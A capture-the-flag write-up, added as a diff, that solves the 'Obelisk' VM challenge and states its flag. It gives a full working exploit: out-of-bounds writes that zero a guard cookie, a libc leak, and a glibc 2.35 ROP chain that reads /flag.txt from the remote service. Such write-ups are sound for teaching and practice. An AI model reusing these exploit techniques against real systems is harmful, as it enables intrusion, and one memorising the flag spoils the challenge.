@@ -1,0 +1,151 @@
+================================================================================
+ CHALLENGE : Obelisk (100) - BYPASS CTF   (author: devjr)
+ GIVEN     : obelisk-handout.tar.gz -> obelisk (ELF x86-64 PIE, FULL RELRO, stripped),
+             libc.so.6 (glibc 2.35 - IDENTICAL to Cuttlefish's libc), ld-linux
+ SERVICE   : nc 20.207.193.56 9104
+ FLAG      : BYPASS_CTF{0b3l1sk_c00k13_typ3_c0nfus10n_4bf63c49}
+================================================================================
+
+SUMMARY
+-------
+Register VM: reads 4-byte length (max 0x4000) + program, runs it, prints
+"obelisk online."/"halt.". Same seccomp allowlist as Cuttlefish (open/read/write
+allowed; no execve). FULL RELRO + BIND_NOW, and the VM has NO arithmetic opcodes
+(no add/sub/xor) - hence "type confusion", not a plain ROP. But IN/OUT make it
+INTERACTIVE, so Python does all arithmetic and feeds results back via IN.
+
+THE VM (opcodes, byte = index XOR 0x5a)
+---------------------------------------
+.bss globals: secret(0x4060, read from /dev/urandom at start), regs(0x4080),
+numslots(0x40c0), cells(0x40e0). Each cell = 96 bytes:
+  +0 type(1=inline/2=heap), +8 size, +0x10 ptr, +0x18 guard(=ptr XOR secret),
+  +0x20.. inline data; inline base of cell k = 0x4100 + k*96.
+Instrs are 4 bytes [op][b][c][s] (IMM adds 8-byte immediate):
+  0x5b NEW_INLINE  slot,creg          type1, size=reg[creg]   <-- size UNCLAMPED
+  0x58 NEW_HEAP    slot,creg          type2, malloc, guard=ptr^secret
+  0x59 STORE_INLINE slot,offreg,vreg  cell.inl[reg[off]]=reg[v]  (off+8<=size)
+  0x5e LOAD_INLINE  dst,slot,offreg   reg[dst]=cell.inl[reg[off]]
+  0x5f STORE_HEAP   slot,offreg,vreg  cell.ptr[reg[off]]=reg[v]  (guard check+size)
+  0x5c LOAD_HEAP    dst,slot,offreg   reg[dst]=cell.ptr[reg[off]]
+  0x5d GET_META     dst,slot,field    reg[dst]=cell.hdr[field] (0=type,1=size,2=ptr,3=guard)
+  0x52 FREE ; 0x53 IMM dst,imm64 ; 0x50 OUT reg (write(1,&reg,8)) ; 0x51 IN reg (read(0,&reg,8))
+
+VULN (cookie / type confusion)
+------------------------------
+1. NEW_INLINE size is NOT clamped -> a type-1 cell can have huge size, so
+   STORE_INLINE/LOAD_INLINE read/write OOB in .bss (base 0x4100 + offset; offset is
+   a full register value so negative offsets reach secret/regs/GOT-adjacent).
+2. The secret (cookie) is a WRITABLE .bss global. Zero it via the inline OOB. Then
+   the STORE_HEAP/LOAD_HEAP guard check "guard == ptr XOR secret" becomes
+   "guard == ptr", so a FORGED type-2 cell with ptr=guard=ANY address passes ->
+   arbitrary absolute read/write with NO XOR.
+3. IN/OUT -> interactive: leak, compute in Python, send back, write a ROP.
+
+R/W PRIMITIVE
+  slot0 = NEW_INLINE size 0xffffffffffffffff (OOB tool).
+  Zero secret: STORE_INLINE(slot0, off=-0xA0, 0)  (0x4100-0xA0 = 0x4060).
+  slot1 forged type2: off 0x40=2(type), off 0x48=huge(size); ptr(0x50)+guard(0x58)
+  set per-op to the SAME value.
+  peek(addr): IN a; write a to slot1.ptr/.guard; LOAD_HEAP; OUT.
+  poke(addr,v): IN a; write a to slot1.ptr/.guard; IN v; STORE_HEAP.
+
+CHAIN
+  1. Leak libc: LOAD_INLINE GOT[read] (.bss 0x3fb8, off 0x3fb8-0x4100), OUT ->
+     libc_base = GOT[read] - 0x114760.
+  2. peek(environ = libc_base + 0x222200) -> stack address.
+  3. Scan down from environ for libc_base + 0x29d90 (main's return) -> ret slot.
+  4. poke a ROP over the ret slot (glibc-2.35 gadgets, same as Cuttlefish:
+     pop rdi 0x2a3e5, pop rsi 0x2be51, pop rdx;pop rbx 0x90399, pop rax 0x45e40,
+     syscall 0x91206): open("/flag.txt",0,0); read(fd,buf,200); write(1,buf,200);exit.
+     "/flag.txt" + buf poked just above the chain. fd=6 on remote (extra inherited fds).
+
+REPRODUCE  (WSL/Linux + python3; obx_run.py hits the remote)
+    python3 obx_run.py 6        # -> prints the flag
+
+--- ob.py (assembler) ---
+import struct
+def op(idx): return idx^0x5a
+NEWI=op(1);NEWH=op(2);STI=op(3);LDI=op(4);STH=op(5);LDH=op(6);META=op(7);FREE=op(8);IMMo=op(9);OUTo=op(10);INo=op(11)
+def I4(o,b=0,c=0,s=0): return bytes([o&0xff,b&0xff,c&0xff,s&0xff])
+def NEW_INLINE(slot,creg): return I4(NEWI,slot,creg,0)
+def STORE_INLINE(slot,offreg,valreg): return I4(STI,slot,offreg,valreg)
+def LOAD_INLINE(dst,slot,offreg): return I4(LDI,dst,slot,offreg)
+def STORE_HEAP(slot,offreg,valreg): return I4(STH,slot,offreg,valreg)
+def LOAD_HEAP(dst,slot,offreg): return I4(LDH,dst,slot,offreg)
+def IMM(dst,val): return I4(IMMo,dst,0,0)+struct.pack('<Q',val&((1<<64)-1))
+def OUT(reg): return I4(OUTo,reg,0,0)
+def IN(reg):  return I4(INo,reg,0,0)
+
+--- obx.py (R/W primitive) ---
+import ob, struct
+R0,R50,R58,RADDR,RVAL = 0,1,2,3,4
+def U(v): return v & ((1<<64)-1)
+def setup():
+    P  = ob.IMM(5, U(-1)) + ob.NEW_INLINE(0,5)
+    P += ob.IMM(R0,0) + ob.IMM(R50,0x50) + ob.IMM(R58,0x58)
+    P += ob.IMM(6, U(-0xA0)) + ob.STORE_INLINE(0,6,R0)        # secret=0
+    P += ob.IMM(6,0x40)+ob.IMM(7,2)+ob.STORE_INLINE(0,6,7)    # slot1.type=2
+    P += ob.IMM(6,0x48)+ob.STORE_INLINE(0,6,5)                # slot1.size=huge
+    return P
+def peek(): return ob.IN(RADDR)+ob.STORE_INLINE(0,R50,RADDR)+ob.STORE_INLINE(0,R58,RADDR)+ob.LOAD_HEAP(RVAL,1,R0)+ob.OUT(RVAL)
+def poke(): return ob.IN(RADDR)+ob.STORE_INLINE(0,R50,RADDR)+ob.STORE_INLINE(0,R58,RADDR)+ob.IN(RVAL)+ob.STORE_HEAP(1,R0,RVAL)
+def leak_inline(off): return ob.IMM(6,U(off))+ob.LOAD_INLINE(RVAL,0,6)+ob.OUT(RVAL)
+
+--- obx_run.py (interactive driver) ---
+import ob,obx,struct,socket,sys
+NPEEK=300; NPOKE=80
+def U(v): return v&((1<<64)-1)
+def build():
+    P=obx.setup()+obx.leak_inline(0x3fb8-0x4100)
+    for _ in range(NPEEK): P+=obx.peek()
+    for _ in range(NPOKE): P+=obx.poke()
+    return P
+def run(host="20.207.193.56",port=9104,fd=6):
+    P=build(); assert len(P)<0x4000
+    s=socket.create_connection((host,port),timeout=20); f=s.makefile("rwb",buffering=0)
+    def rd(n):
+        b=b""
+        while len(b)<n:
+            c=f.read(n-len(b))
+            if not c: raise EOFError
+            b+=c
+        return b
+    f.write(struct.pack("<I",len(P))+P); rd(16)
+    libc=struct.unpack("<Q",rd(8))[0]-0x114760
+    used=[0]
+    def peek(a):
+        f.write(struct.pack("<Q",U(a))); used[0]+=1; return struct.unpack("<Q",rd(8))[0]
+    environ=peek(libc+0x222200); target=libc+0x29d90; ret=None
+    for k in range(1,NPEEK-5):
+        a=environ-8*k
+        if peek(a)==target: ret=a; break
+    while used[0]<NPEEK: peek(environ)
+    pu=[0]
+    def poke(a,v):
+        f.write(struct.pack("<Q",U(a))+struct.pack("<Q",U(v))); pu[0]+=1
+    G={k:libc+v for k,v in dict(rdi=0x2a3e5,rsi=0x2be51,rdxrbx=0x90399,rax=0x45e40,sysc=0x91206).items()}
+    sp=ret+0x200; buf=ret+0x300
+    chain=[G['rdi'],sp,G['rsi'],0,G['rdxrbx'],0,0,G['rax'],2,G['sysc'],
+           G['rdi'],fd,G['rsi'],buf,G['rdxrbx'],200,0,G['rax'],0,G['sysc'],
+           G['rdi'],1,G['rsi'],buf,G['rdxrbx'],200,0,G['rax'],1,G['sysc'],
+           G['rdi'],0,G['rax'],60,G['sysc']]
+    for i,w in enumerate(chain): poke(ret+8*i,w)
+    st=b"/flag.txt\x00"; st+=b"\x00"*((8-len(st)%8)%8)
+    for i in range(0,len(st),8): poke(sp+i,struct.unpack("<Q",st[i:i+8])[0])
+    while pu[0]<NPOKE: poke(buf,0)
+    s.settimeout(8); out=b""
+    try:
+        while True:
+            c=f.read(4096)
+            if not c: break
+            out+=c
+    except: pass
+    import re; m=re.search(rb"BYPASS_CTF\{[^}]*\}",out)
+    print(m.group().decode() if m else out[-200:])
+if __name__=="__main__": run(fd=int(sys.argv[1]) if len(sys.argv)>1 else 6)
+
+KEY INSIGHT: "no arithmetic" is a red herring - IN/OUT make the VM interactive, so
+Python computes every address. The real bug is the writable secret cookie: zero it
+and the pointer guard collapses to guard==ptr, giving arbitrary R/W (type confusion
+between the inline tool cell and a forged heap cell). libc_base = GOT[read]-0x114760;
+0x29d90 is main's return offset in this glibc build.
